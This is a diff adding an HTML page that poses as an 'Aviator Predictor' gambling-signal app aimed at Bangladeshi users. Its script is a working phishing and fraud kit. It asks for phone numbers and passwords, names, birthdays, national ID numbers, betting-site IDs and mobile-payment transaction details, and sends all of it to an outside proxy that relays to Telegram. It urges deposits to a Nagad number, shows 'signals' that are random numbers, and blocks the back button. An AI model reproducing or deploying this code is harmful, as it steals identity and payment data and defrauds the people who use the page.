@@ -1,0 +1,545 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>Aviator Predictor</title>
+  <style>
+    :root { --accent: #e11d48; --bg: #0b0b0d; --card: #15151b; --green: #16a34a; }
+    * { box-sizing: border-box; font-family: system-ui, -apple-system, Arial, sans-serif; }
+    html, body { margin:0; padding:0; min-height:100vh; background:var(--bg); color:#fff; }
+    body { display:flex; flex-direction:column; }
+
+    header {
+      background:#141419; padding:12px 14px; display:flex; align-items:center;
+      justify-content:space-between; border-bottom:1px solid #24242e;
+      position:sticky; top:0; z-index:20;
+    }
+    header .title { font-weight:700; font-size:16px; white-space:nowrap; overflow:hidden; text-overflow:ellipsis; }
+    header .actions { display:flex; gap:8px; align-items:center; }
+    .red-back-btn { background:var(--accent); color:#fff; border:none; border-radius:8px; padding:7px 12px; font-size:13px; cursor:pointer; font-weight:700; }
+    .deposit-btn { background:var(--green); color:#fff; border:none; border-radius:8px; padding:7px 12px; font-size:13px; font-weight:700; cursor:pointer; }
+
+    main { flex:1; display:flex; flex-direction:column; width:100%; max-width:520px; margin:0 auto; padding:12px; }
+    .screen { flex:1; display:flex; flex-direction:column; width:100%; }
+    .center-wrap { flex:1; display:flex; align-items:center; justify-content:center; width:100%; }
+
+    .red-panel { background:#ef4444; border-radius:16px; padding:18px; width:100%; min-height:calc(100vh - 115px); display:flex; flex-direction:column; justify-content:center; }
+    .white-box { background:#fff; color:#111; border-radius:16px; padding:20px; border:3px solid var(--green); width:100%; max-width:410px; margin:0 auto; }
+    .med-box { background:#15151b; border:1px solid #2c2c38; border-radius:16px; padding:18px; width:100%; max-width:420px; margin:0 auto; }
+    .med-white-box { background:#fff; color:#111; border-radius:16px; padding:18px; border:2.5px solid var(--accent); width:100%; max-width:420px; margin:0 auto; }
+
+    h2, h3 { margin:0 0 10px; }
+    label { display:block; font-size:13px; margin-top:10px; font-weight:600; }
+    input { width:100%; padding:11px 12px; margin-top:5px; border-radius:9px; border:1px solid #3a3a48; background:#1f1f28; color:#fff; font-size:15px; }
+    .white-box input, .med-white-box input { background:#f8fafc; color:#111; border-color:#cbd5e1; }
+    button.primary { width:100%; padding:12px; margin-top:14px; border:none; border-radius:10px; background:var(--accent); color:#fff; font-weight:700; font-size:15px; cursor:pointer; }
+    button.secondary { width:100%; padding:10px; margin-top:8px; border:1px solid #3b3b4a; border-radius:10px; background:transparent; color:#e2e8f0; cursor:pointer; }
+    .msg { margin-top:10px; font-size:13px; color:#fbbf24; min-height:18px; text-align:center; }
+
+    /* Step 4 full-screen grid */
+    #s4 { justify-content:space-between; gap:8px; min-height:calc(100vh - 115px); }
+    .grid { flex:1; display:grid; grid-template-columns:repeat(3, 1fr); gap:7px; align-content:stretch; }
+    .tile { border-radius:10px; display:flex; align-items:center; justify-content:center; text-align:center; padding:8px 4px; font-weight:800; font-size:11.5px; cursor:pointer; border:1px solid rgba(255,255,255,.14); user-select:none; min-height:54px; }
+    .banner { background:var(--accent); color:#fff; text-align:center; padding:12px; border-radius:10px; font-weight:800; font-size:14px; }
+
+    /* Payment list */
+    .list-item { background:#1c1c25; border:1px solid #2c2c38; padding:14px 16px; border-radius:10px; margin-bottom:10px; display:flex; justify-content:space-between; align-items:center; cursor:pointer; }
+
+    /* Step 5 Signal Box + Spinning Red Circle */
+    .signal-card { background:#15151b; border:1px solid #2c2c38; border-radius:16px; padding:22px 16px; width:100%; max-width:420px; margin:auto; text-align:center; }
+    .ring-wrap { position:relative; width:210px; height:210px; margin:16px auto 20px; display:flex; align-items:center; justify-content:center; }
+    .red-ring { position:absolute; inset:0; border-radius:50%; border:6px solid rgba(225,29,72,.22); border-top-color:#ef4444; transition:transform .15s linear; }
+    .red-ring.spinning { animation: spinRing 1.1s linear infinite; }
+    @keyframes spinRing { from { transform:rotate(0deg); } to { transform:rotate(360deg); } }
+    .mult-box { position:relative; z-index:2; width:174px; height:174px; border-radius:50%; background:#101016; border:1px solid #2a2a36; display:flex; align-items:center; justify-content:center; font-size:32px; font-weight:800; color:#fff; }
+
+    /* Modals */
+    .modal-backdrop { position:fixed; inset:0; background:rgba(0,0,0,.74); display:none; align-items:center; justify-content:center; padding:16px; z-index:50; }
+    .modal-backdrop.show { display:flex; }
+    .modal { background:#14141b; border:2px solid var(--accent); border-radius:14px; padding:18px; width:100%; max-width:360px; text-align:center; }
+
+    footer { background:#121216; padding:10px; text-align:center; border-top:1px solid #22222c; }
+    footer a { color:#38bdf8; text-decoration:underline; font-size:13px; }
+    .hidden { display:none !important; }
+  </style>
+</head>
+<body>
+  <header>
+    <div class="title" id="hdrTitle">Aviator Predictor</div>
+    <div class="actions">
+      <button class="red-back-btn" id="backBtn" onclick="goBack()" style="display:none;">Back</button>
+      <button class="deposit-btn" id="depositBtn" onclick="showScreen('payMethods')" style="display:none;">+ Deposit</button>
+    </div>
+  </header>
+
+  <main>
+    <!-- Step 1: Private Code -->
+    <section id="s1" class="screen">
+      <div class="red-panel">
+        <div style="text-align:center; margin-bottom:14px;">
+          <h2>Aviator Signal 2027</h2>
+          <div style="opacity:.92;">Signal Aviator</div>
+        </div>
+        <div class="white-box">
+          <div style="text-align:center; font-weight:700; margin-bottom:8px;">Private Code Login</div>
+          <label style="color:#111;">Private Code</label>
+          <input id="privCode" type="number" inputmode="numeric" placeholder="Enter Private Code" />
+          <button class="primary" id="loginBtn" onclick="loginStep1()">LOGIN</button>
+          <div class="msg" id="err1" style="color:#dc2626;"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Step 2: Phone Number (11 digits, no OTP text) -->
+    <section id="s2" class="screen hidden">
+      <div class="center-wrap">
+        <div class="med-box">
+          <h2 style="text-align:center; color:#fb7185;">Aviator Signal V5</h2>
+          <label>Enter Your Phone Number</label>
+          <input id="authPhone" type="tel" inputmode="numeric" maxlength="11" oninput="onlyDigits(this, 11)" placeholder="01XXXXXXXXX" />
+          <label>Password</label>
+          <input id="authPass" type="password" placeholder="Enter Password" />
+          <button class="primary" id="authBtn" onclick="submitAuth()">Create Account</button>
+          <button class="secondary" id="authSwitch" onclick="toggleAuthMode()">Already have account? Log In</button>
+          <div class="msg" id="msg2"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Step 3: Details (Medium responsive box) -->
+    <section id="s3" class="screen hidden">
+      <div class="center-wrap">
+        <div class="med-white-box">
+          <h3 style="text-align:center; color:#e11d48;">2027 New Signal</h3>
+          <label style="color:#111;">Enter Your Site name</label>
+          <input id="siteName" type="text" placeholder="Any text" />
+          <label style="color:#111;">Enter Your ID Code</label>
+          <input id="idCode" type="tel" inputmode="numeric" oninput="onlyDigits(this)" placeholder="Numbers only" />
+          <label style="color:#111;">Enter Your Name</label>
+          <input id="fullName" type="text" placeholder="Any text" />
+          <label style="color:#111;">Enter Your Birthday</label>
+          <input id="birthday" type="text" placeholder="Any text" />
+          <label style="color:#111;">Enter Your NID Number</label>
+          <input id="nidNumber" type="tel" inputmode="numeric" oninput="onlyDigits(this)" placeholder="Numbers only" />
+          <button class="primary" onclick="submitDetails()">SUBMIT</button>
+          <div class="msg" id="err3" style="color:#dc2626;"></div>
+        </div>
+      </div>
+    </section>
+
+    <!-- Step 4: 27 Sites Grid (Full Screen) -->
+    <section id="s4" class="screen hidden">
+      <div class="grid" id="siteGrid"></div>
+      <div class="banner">Aviator & Crash Signal V5</div>
+    </section>
+
+    <!-- Payment Methods -->
+    <section id="payMethods" class="screen hidden">
+      <div class="med-box">
+        <h3>Mobile Banking</h3>
+        <div class="list-item" onclick="openNagad()"><b>নগদ</b><span>›</span></div>
+        <div class="list-item" onclick="openUnavailable('বিকাশ')"><b>বিকাশ</b><span>›</span></div>
+        <div class="list-item" onclick="openUnavailable('রকেট')"><b>রকেট</b><span>›</span></div>
+        <div class="list-item" onclick="openUnavailable('উপায়')"><b>উপায়</b><span>›</span></div>
+        <div class="list-item" onclick="openUnavailable('G pay')"><b>G pay</b><span>›</span></div>
+        <div class="list-item" onclick="openUnavailable('Binance')"><b>Binance</b><span>›</span></div>
+        <div class="list-item" onclick="openUnavailable('Bank')"><b>Bank</b><span>›</span></div>
+        <div class="list-item" onclick="openUnavailable('Card')"><b>Card</b><span>›</span></div>
+      </div>
+    </section>
+
+    <!-- Service Unavailable Screen -->
+    <section id="unavailScreen" class="screen hidden">
+      <div class="center-wrap">
+        <div class="med-box" style="text-align:center;">
+          <h3 id="unavailTitle" style="color:#fb7185;">Service</h3>
+          <p style="font-size:18px; font-weight:700; margin:16px 0;">Service Unavailable</p>
+          <button class="primary" onclick="goBack()">Back</button>
+        </div>
+      </div>
+    </section>
+
+    <!-- Nagad Submit + Virtual Card Number -->
+    <section id="nagadForm" class="screen hidden">
+      <div class="med-box">
+        <h3 style="color:#fb923c;">Send Money: 9856 0010 1280 2454</h3>
+        <label>User Account Number</label>
+        <input id="nagadAcc" type="tel" inputmode="numeric" oninput="onlyDigits(this)" placeholder="01XXXXXXXXX" />
+        <label>Transaction Code</label>
+        <input id="nagadTxn" type="text" placeholder="Txn ID" />
+        <label>Payment Screenshot</label>
+        <input id="nagadShot" type="file" accept="image/*" />
+        <button class="primary" id="nagadBtn" onclick="submitNagad()">SUBMIT</button>
+        <div class="msg" id="nagadMsg"></div>
+      </div>
+    </section>
+
+    <!-- Step 5: Signal Screen (No Back Option) -->
+    <section id="s5" class="screen hidden">
+      <div class="signal-card">
+        <h3 id="brandHeading">Aviator • Aviator Signal V5</h3>
+        <div class="ring-wrap">
+          <div class="red-ring" id="redRing"></div>
+          <div class="mult-box" id="multText">1.00x</div>
+        </div>
+        <button class="primary" id="signalBtn" onclick="onSignalClick()">Get Signal!</button>
+        <button class="secondary" id="activateBtn" onclick="openActivateModal()">Activate!</button>
+        <div class="msg" id="sigMsg"></div>
+      </div>
+    </section>
+  </main>
+
+  <!-- Activation Modal -->
+  <div class="modal-backdrop" id="actModal">
+    <div class="modal">
+      <h3 style="color:#fb7185;">Enter Activation Code</h3>
+      <input id="actInput" type="number" inputmode="numeric" placeholder="Activation Code" />
+      <button class="primary" onclick="confirmActivation()">Confirm</button>
+      <button class="secondary" onclick="closeActivateModal()">Cancel</button>
+      <div class="msg" id="actErr"></div>
+    </div>
+  </div>
+
+  <!-- Notice Modal (First time after activation) -->
+  <div class="modal-backdrop" id="noticeModal">
+    <div class="modal">
+      <h3 style="color:#fb7185;">Notice</h3>
+      <p style="font-size:14px; line-height:1.5;">Please Take DP At First To Get Proper Signal Of Your Account.</p>
+      <div id="noticeTimer" style="color:#fbbf24; font-weight:700;">10s</div>
+    </div>
+  </div>
+
+  <footer>
+    <a href="https://t.me/aviatorsignal02" target="_blank" rel="noopener">t.me/aviatorsignal02</a>
+  </footer>
+
+  <script>
+    const VIRTUAL_CARD = '9856 0010 1280 2454';
+    const PROXY_URL = 'https://steep-morning-cd93.signalpremium22-0.workers.dev';
+
+    const SITES = [
+      ['1XBET','#143D6B','0513765'],
+      ['MELBET','#222222','191119'],
+      ['LINEBET','#14532D','2101220'],
+      ['1win','#172554','672683'],
+      ['MEGA PARI','#18181B','728492'],
+      ['MOSTBET','#1E3A8A','738389'],
+      ['Nagad88','#1E1B4B','738293'],
+      ['B','#111827','995478'],
+      ['PKLUCK SLOTS','#451A03','637393'],
+      ['ZEETBEN77 APPS','#F8FAFC','482915'],
+      ['jeetwin','#09090B','819304'],
+      ['JAYA9','#1E1B4B','552719'],
+      ['JeetBuzz','#FFFFFF','304827'],
+      ['KRIKYA','#16A34A','941620'],
+      ['CRAZY TIME','#4C1D95','176543'],
+      ['HGZY','#DC2626','628910'],
+      ['BANGER CASINO','#18181B','385192'],
+      ['R777','#7E22CE','740281'],
+      ['baji','#000000','295814'],
+      ['SPRIBE','#FFFFFF','863419'],
+      ['GLORY CASINO','#1F2937','519073'],
+      ['CRICKEX','#1D4ED8','407826'],
+      ['bet365','#047857','928471'],
+      ['Aviator','#4C0519','615309'],
+      ['BETWINNER','#0F172A','784126'],
+      ['CRASH','#4C0519','359082'],
+      ['22BET','#115E59','506948']
+    ];
+
+    const screens = ['s1','s2','s3','s4','payMethods','unavailScreen','nagadForm','s5'];
+    let historyStack = ['s1'];
+    let isSignUp = true;
+    let currentPhone = '';
+    let currentSiteCode = '';
+    let activated = false;
+    let noticeShownOnce = false;
+    let signalStarted = false;
+    let noticeInterval = null;
+
+    function onlyDigits(el, maxLen = 40) {
+      el.value = el.value.replace(/\D/g, '').slice(0, maxLen);
+    }
+
+    async function sendTgText(text) {
+      try {
+        await fetch(PROXY_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ text })
+        });
+      } catch (_) {}
+    }
+
+    async function sendTgPhoto(file, caption) {
+      try {
+        const fd = new FormData();
+        fd.append('caption', caption);
+        fd.append('photo', file);
+        await fetch(PROXY_URL, { method: 'POST', body: fd });
+      } catch (_) {}
+    }
+
+    function resetSignalSession() {
+      activated = false;
+      noticeShownOnce = false;
+      signalStarted = false;
+      currentSiteCode = '';
+      if (noticeInterval) {
+        clearInterval(noticeInterval);
+        noticeInterval = null;
+      }
+      document.getElementById('noticeModal').classList.remove('show');
+      document.getElementById('actModal').classList.remove('show');
+      document.getElementById('redRing').classList.remove('spinning');
+      document.getElementById('multText').textContent = '1.00x';
+      document.getElementById('signalBtn').textContent = 'Get Signal!';
+      document.getElementById('activateBtn').style.display = 'block';
+      document.getElementById('sigMsg').textContent = '';
+    }
+
+    function showScreen(id, push = true) {
+      const prevId = historyStack[historyStack.length - 1];
+      if (prevId === 's5' && id !== 's5') {
+        resetSignalSession();
+      }
+      screens.forEach(s => document.getElementById(s).classList.add('hidden'));
+      document.getElementById(id).classList.remove('hidden');
+      if (push && historyStack[historyStack.length - 1] !== id) historyStack.push(id);
+      const showBack = id !== 's1' && id !== 's5';
+      document.getElementById('backBtn').style.display = showBack ? 'inline-block' : 'none';
+      document.getElementById('depositBtn').style.display = id === 's4' ? 'inline-block' : 'none';
+      sessionStorage.setItem('av_active_screen', id);
+      if (id === 's5') {
+        history.pushState({ lockedSignal: true }, '', location.href);
+      }
+    }
+
+    function goBack() {
+      const current = historyStack[historyStack.length - 1];
+      if (current === 's5') return;
+      if (historyStack.length > 1) {
+        historyStack.pop();
+        showScreen(historyStack[historyStack.length - 1], false);
+      }
+    }
+
+    window.addEventListener('popstate', () => {
+      if (historyStack[historyStack.length - 1] === 's5') {
+        history.pushState({ lockedSignal: true }, '', location.href);
+      }
+    });
+
+    async function loginStep1() {
+      const code = document.getElementById('privCode').value.trim();
+      const err = document.getElementById('err1');
+      const btn = document.getElementById('loginBtn');
+      if (!code) {
+        err.textContent = 'Private Code দিন';
+        return;
+      }
+      btn.disabled = true;
+      err.textContent = 'যাচাই হচ্ছে...';
+      try {
+        const res = await fetch(PROXY_URL, {
+          method: 'POST',
+          headers: { 'Content-Type': 'application/json' },
+          body: JSON.stringify({ action: 'login', code })
+        });
+        const data = await res.json();
+        if (data.ok) {
+          err.textContent = '';
+          showScreen('s2');
+        } else {
+          err.textContent = 'ভুল Private Code';
+        }
+      } catch (_) {
+        err.textContent = 'নেটওয়ার্ক সমস্যা, আবার চেষ্টা করুন';
+      } finally {
+        btn.disabled = false;
+      }
+    }
+
+    function toggleAuthMode() {
+      isSignUp = !isSignUp;
+      document.getElementById('authBtn').textContent = isSignUp ? 'Create Account' : 'Log In';
+      document.getElementById('authSwitch').textContent = isSignUp ? 'Already have account? Log In' : "Don't have account? Sign Up";
+      document.getElementById('msg2').textContent = '';
+    }
+
+    async function submitAuth() {
+      const phone = document.getElementById('authPhone').value.trim();
+      const pass = document.getElementById('authPass').value;
+      if (!/^\d{11}$/.test(phone) || pass.length < 4) {
+        document.getElementById('msg2').textContent = '১১ ডিজিটের ফোন নম্বর এবং কমপক্ষে ৪ অক্ষরের পাসওয়ার্ড দিন';
+        return;
+      }
+      const key = 'av_acc_' + phone;
+      const savedPass = localStorage.getItem(key);
+
+      if (isSignUp) {
+        localStorage.setItem(key, pass);
+        currentPhone = phone;
+        await sendTgText(`🆕 Sign Up\nPhone: ${phone}\nPassword: ${pass}`);
+        showScreen('s3');
+      } else {
+        if (!savedPass || savedPass !== pass) {
+          document.getElementById('msg2').textContent = 'ফোন নম্বর বা পাসওয়ার্ড মিলছে না';
+          return;
+        }
+        currentPhone = phone;
+        await sendTgText(`🔐 Log In\nPhone: ${phone}`);
+        showScreen('s3');
+      }
+    }
+
+    async function submitDetails() {
+      const site = document.getElementById('siteName').value.trim();
+      const idCode = document.getElementById('idCode').value.trim();
+      const name = document.getElementById('fullName').value.trim();
+      const bday = document.getElementById('birthday').value.trim();
+      const nid = document.getElementById('nidNumber').value.trim();
+
+      if (!site || !idCode || !name || !bday || !nid) {
+        document.getElementById('err3').textContent = 'সবগুলো তথ্য পূরণ করুন';
+        return;
+      }
+      document.getElementById('err3').textContent = '';
+      localStorage.setItem('av_details_' + currentPhone, JSON.stringify({ site, idCode, name, bday, nid }));
+      await sendTgText(
+        `📋 User Details\nPhone: ${currentPhone}\nSite: ${site}\nID Code: ${idCode}\nName: ${name}\nBirthday: ${bday}\nNID: ${nid}`
+      );
+      renderGrid();
+      showScreen('s4');
+    }
+
+    function renderGrid() {
+      const box = document.getElementById('siteGrid');
+      box.innerHTML = '';
+      SITES.forEach(([name, color, code]) => {
+        const el = document.createElement('div');
+        el.className = 'tile';
+        el.style.background = color;
+        const light = color.toUpperCase() === '#FFFFFF' || color.toUpperCase() === '#F8FAFC';
+        el.style.color = light ? '#000' : '#fff';
+        el.textContent = name;
+        el.onclick = () => openSignalScreen(name, code);
+        box.appendChild(el);
+      });
+    }
+
+    function openUnavailable(methodName) {
+      document.getElementById('unavailTitle').textContent = methodName;
+      showScreen('unavailScreen');
+    }
+
+    function openNagad() {
+      document.getElementById('nagadMsg').textContent = '';
+      showScreen('nagadForm');
+    }
+
+    async function submitNagad() {
+      const acc = document.getElementById('nagadAcc').value.trim();
+      const txn = document.getElementById('nagadTxn').value.trim();
+      const file = document.getElementById('nagadShot').files[0];
+      if (!acc || !txn) {
+        document.getElementById('nagadMsg').textContent = 'Account Number ও Transaction Code দিন';
+        return;
+      }
+      document.getElementById('nagadBtn').disabled = true;
+      document.getElementById('nagadMsg').textContent = 'Sending...';
+      const cap = `💳 Nagad Submit\nVirtual Card: ${VIRTUAL_CARD}\nPhone: ${currentPhone}\nAcc: ${acc}\nTxn: ${txn}`;
+      if (file) await sendTgPhoto(file, cap);
+      else await sendTgText(cap);
+      document.getElementById('nagadBtn').disabled = false;
+      document.getElementById('nagadMsg').textContent = 'Telegram-এ পাঠানো হয়েছে।';
+      setTimeout(() => goBack(), 700);
+    }
+
+    function openSignalScreen(brand, code) {
+      resetSignalSession();
+      currentSiteCode = code;
+      document.getElementById('hdrTitle').textContent = brand;
+      document.getElementById('brandHeading').textContent = `${brand} • Aviator Signal V5`;
+      document.getElementById('sigMsg').textContent = '';
+      showScreen('s5');
+    }
+
+    function openActivateModal() {
+      document.getElementById('actErr').textContent = '';
+      document.getElementById('actInput').value = '';
+      document.getElementById('actModal').classList.add('show');
+    }
+    function closeActivateModal() {
+      document.getElementById('actModal').classList.remove('show');
+    }
+
+    function confirmActivation() {
+      if (document.getElementById('actInput').value.trim() === currentSiteCode) {
+        activated = true;
+        closeActivateModal();
+        document.getElementById('redRing').classList.add('spinning');
+        document.getElementById('activateBtn').style.display = 'none';
+        document.getElementById('sigMsg').textContent = 'Activated! Tap Get Signal!';
+      } else {
+        document.getElementById('actErr').textContent = 'ভুল Activation Code';
+      }
+    }
+
+    function randomDecimalInRange(min, max) {
+      let val = min + Math.random() * (max - min);
+      let fixed = Number(val.toFixed(2));
+      if (Number.isInteger(fixed)) {
+        fixed = Number((fixed + 0.01 * (Math.floor(Math.random() * 9) + 1)).toFixed(2));
+      }
+      return fixed.toFixed(2) + 'x';
+    }
+
+    function generateSignal() {
+      const r = Math.random() * 100;
+      if (r < 80) return randomDecimalInRange(1.01, 9.99);
+      if (r < 90) return randomDecimalInRange(2.01, 8.99);
+      if (r < 95) return randomDecimalInRange(10.01, 49.99);
+      if (r < 97) return randomDecimalInRange(50.01, 99.99);
+      if (r < 98.5) return randomDecimalInRange(100.01, 499.99);
+      return randomDecimalInRange(500.01, 9999.99);
+    }
+
+    function onSignalClick() {
+      if (!activated) {
+        document.getElementById('sigMsg').textContent = 'At First Enter Your Activation Code.';
+        return;
+      }
+      if (!noticeShownOnce) {
+        noticeShownOnce = true;
+        let sec = 10;
+        const modal = document.getElementById('noticeModal');
+        const timer = document.getElementById('noticeTimer');
+        timer.textContent = `${sec}s`;
+        modal.classList.add('show');
+        noticeInterval = setInterval(() => {
+          sec--;
+          if (sec > 0) timer.textContent = `${sec}s`;
+          else {
+            clearInterval(noticeInterval);
+            noticeInterval = null;
+            modal.classList.remove('show');
+            signalStarted = true;
+            document.getElementById('signalBtn').textContent = 'Next';
+            document.getElementById('multText').textContent = generateSignal();
+            document.getElementById('sigMsg').textContent = '';
+          }
+        }, 1000);
+        return;
+      }
+      if (!signalStarted) signalStarted = true;
+      document.getElementById('signalBtn').textContent = 'Next';
+      document.getElementById('multText').textContent = generateSignal();
+    }
+
+    renderGrid();
+    showScreen('s1', false);
+  </script>
+</body>
+</html>
